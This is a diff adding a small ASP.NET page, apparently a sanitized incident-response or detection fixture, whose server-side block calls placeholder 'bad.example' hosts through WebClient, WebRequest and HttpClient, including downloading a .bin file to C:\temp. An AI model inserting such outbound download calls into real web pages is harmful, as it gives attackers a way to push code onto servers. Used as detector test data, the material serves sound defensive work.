@@ -1,0 +1,13 @@
+<!DOCTYPE html>
+<html><body>
+<%
+' Sanitized ASP.NET IR: WebClient / HttpClient / WebRequest leftovers
+Dim wc As New System.Net.WebClient()
+wc.DownloadString("https://asp-dlstr.bad.example/s")
+wc.DownloadFile("https://asp-dlfile.bad.example/f.bin", "C:\temp\f.bin")
+Dim req = System.Net.WebRequest.Create("https://asp-wreq.bad.example/r")
+Dim client As New System.Net.Http.HttpClient()
+Await client.GetAsync("https://asp-getasync.bad.example/a")
+Await client.GetStringAsync("https://asp-getstr.bad.example/g")
+%>
+</body></html>
